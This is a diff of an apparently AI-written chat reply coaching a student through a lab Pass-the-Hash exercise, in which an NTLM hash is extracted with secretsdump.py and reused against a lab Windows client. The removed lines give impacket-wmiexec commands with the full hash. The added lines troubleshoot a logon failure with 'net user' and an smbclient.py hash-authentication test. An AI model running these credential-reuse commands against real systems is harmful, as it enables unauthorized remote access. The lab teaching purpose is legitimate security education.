@@ -1,25 +1,17 @@
-Good — mystery solved: it's **32 characters**, confirmed by `awk`. The earlier "31" count was just me (and you) miscounting by eye in chat — the hash was correct all along. Good that we verified rather than assumed, but no actual problem here.
+`STATUS_LOGON_FAILURE` here specifically means the NTLM handshake itself rejected the hash — that's different from the `rpc_s_access_denied` you got earlier (which was an *authorization* problem after a successful logon). This looks like the credential itself isn't being accepted.
 
-Yes, this is worth a screenshot — it documents you verifying the hash integrity before using it, which is a nice bit of rigor for the report.
+A few real possibilities, and let's check the simplest one first — **local account lockout**. CLIENT01's local lockout policy is separate from the domain's (which you confirmed earlier has threshold 0) — given how many password attempts have happened today, `labuser` may have gotten locked out *locally* on CLIENT01 without us checking.
 
-**Name it:**
-`OptionalLab_20_NTLM_Hash_Verification.png`
-Caption: *Confirming the NTLM hash length for labuser (32 hex characters) extracted via secretsdump.py, verifying the hash is valid before use in the Pass-the-Hash attack.*
-
-**Now, the actual Pass-the-Hash attack.** Use `labuser`'s real hash:
+**On CLIENT01, PowerShell as Administrator:**
+```powershell
+net user labuser
 ```
-aad3b435b51404eeaad3b435b51404ee:e19ccf75ee54e06b6a5907af13cef42
-```
-(format is `LMHASH:NTHASH` — the first part is the empty-LM-hash constant, totally normal)
+Look specifically at the "Account active" line and any lockout-related field.
 
-From Ubuntu, authenticate to CLIENT01 using only the hash, no password:
+**Also, let's isolate whether this is a WMI/DCOM-specific issue or the hash itself, using a simpler protocol first:**
 ```bash
-impacket-wmiexec -hashes aad3b435b51404eeaad3b435b51404ee:e19ccf75ee54e06b6a5907af13cef42 labuser@192.168.56.11
+smbclient.py -hashes aad3b435b51404eeaad3b435b51404ee:e19ccf75ee54e06b6a5907af13cef42 labuser@192.168.56.11
 ```
+This just tests basic SMB auth with the hash — if this also fails with LOGON_FAILURE, the hash/account itself is the problem (lockout, or the hash is stale from a password change we're not aware of). If this succeeds but `wmiexec` still fails, it's specifically a WMI/DCOM permission issue, and we'd check `labuser`'s local admin group membership instead.
 
-If that command name doesn't exist (same pattern as `GetUserSPNs.py`), try:
-```bash
-wmiexec.py -hashes aad3b435b51404eeaad3b435b51404ee:e19ccf75ee54e06b6a5907af13cef42 labuser@192.168.56.11
-```
-
-Paste what comes back — if it drops you into a shell, run `whoami` and `hostname` inside it to confirm, since that's your direct proof the hash alone got you access.
+Paste both outputs — `net user labuser` first and the `smbclient.py` attempt — before we guess further.
